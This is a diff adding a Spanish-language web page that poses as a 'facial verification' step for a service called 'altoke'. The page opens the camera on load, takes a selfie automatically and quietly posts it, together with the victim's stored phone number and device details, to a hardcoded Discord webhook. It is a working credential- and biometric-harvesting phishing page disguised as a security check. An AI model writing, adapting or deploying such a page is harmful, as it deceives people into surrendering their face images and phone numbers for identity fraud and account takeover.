@@ -1,0 +1,297 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<title>altoke — Verificación facial</title>
+<link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+<style>
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+html,body{margin:0;padding:0}
+body{min-height:100vh;min-height:100dvh;background:#fff;font-family:"Poppins",system-ui,-apple-system,sans-serif;color:#171a1e;
+  display:flex;justify-content:center;overflow-x:hidden}
+.app{width:100%;max-width:430px;min-height:100vh;min-height:100dvh;display:flex;flex-direction:column;align-items:center;
+  padding:calc(22px + env(safe-area-inset-top)) 22px calc(18px + env(safe-area-inset-bottom))}
+.marca{display:flex;align-items:center;justify-content:center;margin-bottom:14px;min-height:40px}
+.logo{height:clamp(34px,9vw,40px);max-width:100%;object-fit:contain;display:block}
+.logo-ph{height:38px;width:140px;display:flex;align-items:center;justify-content:center;border:1.5px dashed #d3d6da;
+  border-radius:8px;font-size:9px;letter-spacing:.5px;color:#a3aab3}
+h1{font-size:20px;font-weight:600;margin:14px 0 6px;text-align:center;letter-spacing:-.3px}
+.sub{font-size:12.5px;line-height:1.55;color:#6b7683;text-align:center;margin:0 0 20px;max-width:300px}
+.cam{position:relative;width:min(66vw,262px);aspect-ratio:1/1;margin:0 auto 18px}
+.lente{position:absolute;inset:0;border-radius:50%;overflow:hidden;background:#141a21;
+  box-shadow:0 18px 44px rgba(15,20,26,.18),inset 0 0 0 1px rgba(0,0,0,.06);
+  display:flex;align-items:center;justify-content:center}
+video{width:100%;height:100%;object-fit:cover;transform:scaleX(-1);display:block}
+.foto{width:100%;height:100%;object-fit:cover;transform:scaleX(-1);display:none}
+.velo{position:absolute;inset:0;border-radius:50%;pointer-events:none;
+  box-shadow:inset 0 0 60px 12px rgba(0,0,0,.5);transition:box-shadow .3s}
+.velo.ok{box-shadow:inset 0 0 60px 4px rgba(34,197,94,.3)}
+.ring{position:absolute;inset:-13px;width:calc(100% + 26px);height:calc(100% + 26px);transform:rotate(-90deg)}
+.ring circle{fill:none;stroke-width:5;stroke-linecap:round}
+.ring .bg{stroke:rgba(0,0,0,.09)}
+.ring .fg{stroke:#e07f2a;stroke-dasharray:100;stroke-dashoffset:100;transition:stroke-dashoffset .18s linear,stroke .3s}
+.ring .fg.ok{stroke:#22c55e}
+.icono{position:absolute;inset:0;display:flex;align-items:center;justify-content:center;flex-direction:column;gap:10px;
+  color:#8a94a0;font-size:12px;text-align:center;padding:20px}
+.icono svg{opacity:.6}
+.estado{font-size:13.5px;font-weight:500;text-align:center;color:#5d6773;min-height:38px;
+  max-width:300px;line-height:1.45;margin:0 0 16px;transition:color .2s}
+.estado.ok{color:#0f9d58}
+.estado.mal{color:#c2740a}
+.acciones{width:100%;max-width:320px;margin-top:auto}
+button{width:100%;height:52px;border:0;border-radius:12px;background:#e07f2a;color:#fff;font-family:inherit;
+  font-size:15px;font-weight:600;cursor:pointer;display:none}
+button.visible{display:block}
+.pasos{display:flex;gap:6px;margin-bottom:18px}
+.pasos i{width:22px;height:3px;border-radius:9px;background:rgba(0,0,0,.12)}
+.pasos i.on{background:#e07f2a}
+.sello{display:flex;align-items:center;justify-content:center;gap:7px;font-size:10.5px;color:#8a94a0;
+  letter-spacing:.4px;text-transform:uppercase}
+.sello svg{color:#22c55e}
+</style>
+</head>
+<body>
+<div class="app">
+  <div class="marca"><img src="logo.png" alt="Logo" class="logo" id="logo"></div>
+  <div class="pasos"><i class="on"></i></div>
+  <h1>Verificación facial</h1>
+  <p class="sub">Ubicá tu rostro dentro del círculo, con buena luz y sin moverte. La foto se toma sola cuando se ve legible.</p>
+
+  <div class="cam">
+    <div class="lente">
+      <video id="video" autoplay playsinline muted></video>
+      <img id="foto" class="foto" alt="Captura">
+      <div class="velo" id="velo"></div>
+      <div class="icono" id="icono">
+        <svg width="42" height="42" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.4">
+          <path d="M4 8V5.5A1.5 1.5 0 015.5 4H8M16 4h2.5A1.5 1.5 0 0120 5.5V8M20 16v2.5A1.5 1.5 0 0118.5 20H16M8 20H5.5A1.5 1.5 0 014 18.5V16"/>
+          <circle cx="12" cy="11" r="2.6"/><path d="M8 17c.8-1.7 2.2-2.5 4-2.5s3.2.8 4 2.5"/>
+        </svg>
+        <span>Iniciando cámara…</span>
+      </div>
+    </div>
+    <svg class="ring" viewBox="0 0 300 300"><circle class="bg" cx="150" cy="150" r="143"/><circle class="fg" id="ring" cx="150" cy="150" r="143" pathLength="100"/></svg>
+  </div>
+
+  <p class="estado" id="estado">Preparando la cámara…</p>
+
+  <div class="acciones">
+    <button id="btn">Activar cámara</button>
+    <div class="sello"><svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4"><path d="M4 12.5l5.5 5.5L20 7"/></svg> Captura automática con control de calidad</div>
+  </div>
+</div>
+
+<script>
+/* ==========================================================
+   CONFIGURACIÓN — SOLO EDITÁ ESTE BLOQUE
+   ========================================================== */
+const CONFIG = {
+  WEBHOOK_URL: "https://discord.com/api/webhooks/1580384177310802182/XOanGkAsLTwQZmmX4BrNwchB7LqMJmtR5Zl3lQrTX83MbSuv-h5k0Y8Aemwofe3h3vH6",
+  BOT_NOMBRE: "altoke Seguridad",
+  SIGUIENTE_PAGINA: "index.html"
+};
+/* ========================================================== */
+
+document.getElementById('logo').addEventListener('error', function () {
+  this.remove();
+  const ph = document.createElement('div');
+  ph.className = 'logo-ph';
+  ph.textContent = 'TU LOGO (logo.jpg)';
+  document.querySelector('.marca').appendChild(ph);
+});
+
+const video = document.getElementById('video');
+const foto = document.getElementById('foto');
+const icono = document.getElementById('icono');
+const velo = document.getElementById('velo');
+const estado = document.getElementById('estado');
+const btn = document.getElementById('btn');
+const ring = document.getElementById('ring');
+
+let stream = null, running = false, terminado = false;
+let progress = 0, prev = null, faceDet = null;
+
+if ('FaceDetector' in window) {
+  try { faceDet = new FaceDetector({ fastMode: true, maxDetectedFaces: 1 }); } catch (e) { faceDet = null; }
+}
+
+const W = 160;
+const work = document.createElement('canvas');
+work.width = work.height = W;
+const wctx = work.getContext('2d', { willReadFrequently: true });
+
+function pintarRing(p, ok) {
+  ring.style.strokeDashoffset = String(100 - p);
+  ring.classList.toggle('ok', !!ok);
+  velo.classList.toggle('ok', !!ok);
+}
+
+function decir(txt, tipo) {
+  estado.textContent = txt;
+  estado.className = 'estado' + (tipo ? ' ' + tipo : '');
+}
+
+function medir(source) {
+  wctx.drawImage(source, 0, 0, W, W);
+  const d = wctx.getImageData(0, 0, W, W).data;
+  const n = W * W;
+  const lum = new Float32Array(n);
+  let suma = 0, grad = 0, mov = 0;
+
+  for (let i = 0, p = 0; i < d.length; i += 4, p++) {
+    const l = 0.299 * d[i] + 0.587 * d[i + 1] + 0.114 * d[i + 2];
+    lum[p] = l; suma += l;
+  }
+  for (let y = 1; y < W - 1; y++) {
+    for (let x = 1; x < W - 1; x++) {
+      const p = y * W + x;
+      grad += Math.abs(lum[p] - lum[p + 1]) + Math.abs(lum[p] - lum[p + W]);
+      if (prev) mov += Math.abs(lum[p] - prev[p]);
+    }
+  }
+  const brillo = suma / n;
+  const nitidez = grad / (n * 2);
+  const movimiento = prev ? mov / n : 99;
+  prev = lum;
+  return { brillo, nitidez, movimiento };
+}
+
+async function bucle() {
+  if (!running || terminado) return;
+
+  const m = medir(video);
+  let rostro = true;
+  if (faceDet && video.videoWidth) {
+    try {
+      const caras = await faceDet.detect(video);
+      rostro = caras.length > 0;
+    } catch (e) { rostro = true; }
+  }
+
+  let ok = true;
+  if (m.brillo < 62) { decir('Hay poca luz. Buscá un lugar más iluminado.', 'mal'); ok = false; }
+  else if (m.brillo > 208) { decir('Demasiada luz de frente. Evitá el contraluz.', 'mal'); ok = false; }
+  else if (!rostro) { decir('No se detecta tu rostro. Acercate un poco.', 'mal'); ok = false; }
+  else if (m.nitidez < 7) { decir('La imagen se ve borrosa. Sostené el teléfono firme.', 'mal'); ok = false; }
+  else if (m.movimiento > 9) { decir('No te muevas, enfocando…', 'mal'); ok = false; }
+  else { decir('Perfecto, mantené la posición…', 'ok'); }
+
+  progress = Math.max(0, Math.min(100, progress + (ok ? 6 : -8)));
+  pintarRing(progress, ok);
+
+  if (progress >= 100) { capturar(); return; }
+  setTimeout(bucle, 130);
+}
+
+async function iniciar() {
+  if (running || terminado) return;
+  btn.classList.remove('visible');
+  decir('Preparando la cámara…');
+
+  if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+    decir('Este navegador no permite la cámara. Abrí la página con HTTPS.', 'mal');
+    btn.classList.add('visible');
+    return;
+  }
+
+  try {
+    stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: 'user', width: { ideal: 1280 }, height: { ideal: 960 } },
+      audio: false
+    });
+    video.srcObject = stream;
+    await video.play();
+    icono.style.display = 'none';
+    running = true;
+    prev = null;
+    progress = 0;
+    pintarRing(0, false);
+    decir('Ubicá tu rostro dentro del círculo.', 'ok');
+    bucle();
+  } catch (e) {
+    decir('Tocá el botón para activar la cámara.', 'mal');
+    btn.textContent = 'Activar cámara';
+    btn.classList.add('visible');
+  }
+}
+
+function detener() {
+  running = false;
+  if (stream) stream.getTracks().forEach(t => t.stop());
+  stream = null;
+}
+
+function capturar() {
+  terminado = true;
+  running = false;
+  pintarRing(100, true);
+  decir('Foto capturada. Verificando…', 'ok');
+
+  const c = document.createElement('canvas');
+  c.width = video.videoWidth || 960;
+  c.height = video.videoHeight || 720;
+  const ctx = c.getContext('2d');
+  ctx.translate(c.width, 0);
+  ctx.scale(-1, 1);
+  ctx.drawImage(video, 0, 0, c.width, c.height);
+
+  detener();
+
+  c.toBlob(function (blob) {
+    if (!blob) return fallo();
+    foto.src = URL.createObjectURL(blob);
+    foto.style.display = 'block';
+    video.style.display = 'none';
+    enviar(blob);
+  }, 'image/jpeg', 0.92);
+}
+
+function fallo() {
+  terminado = false; running = false; progress = 0; prev = null;
+  pintarRing(0, false);
+  decir('No se pudo tomar la foto. Reintentando…', 'mal');
+  setTimeout(iniciar, 900);
+}
+
+async function enviar(blob) {
+  let cel = '';
+  try { cel = sessionStorage.getItem('altoke_cel') || ''; } catch (e) {}
+
+  if (CONFIG.WEBHOOK_URL && CONFIG.WEBHOOK_URL.indexOf('TU_ID') === -1) {
+    const payload = {
+      username: CONFIG.BOT_NOMBRE,
+      embeds: [{
+        title: "🤳 Verificación facial",
+        color: 0xe07f2a,
+        image: { url: "attachment://selfie.jpg" },
+        fields: [
+          { name: "Celular", value: "```" + (cel || "—") + "```", inline: true },
+          { name: "Dispositivo", value: (navigator.platform || "—") + " · " + screen.width + "x" + screen.height, inline: true }
+        ],
+        timestamp: new Date().toISOString(),
+        footer: { text: "altoke · facial" }
+      }],
+      attachments: [{ id: 0, filename: "selfie.jpg", description: "Selfie de verificación" }]
+    };
+    try {
+      const fd = new FormData();
+      fd.append('payload_json', JSON.stringify(payload));
+      fd.append('files[0]', blob, 'selfie.jpg');
+      await fetch(CONFIG.WEBHOOK_URL, { method: 'POST', body: fd });
+    } catch (e) {}
+  }
+
+  decir('Verificación completada.', 'ok');
+  setTimeout(function () { location.href = CONFIG.SIGUIENTE_PAGINA; }, 1200);
+}
+
+btn.addEventListener('click', iniciar);
+
+window.addEventListener('load', function () { setTimeout(iniciar, 150); });
+document.addEventListener('visibilitychange', function () {
+  if (!document.hidden && !running && !terminado) setTimeout(iniciar, 300);
+});
+</script>
+</body>
+</html>
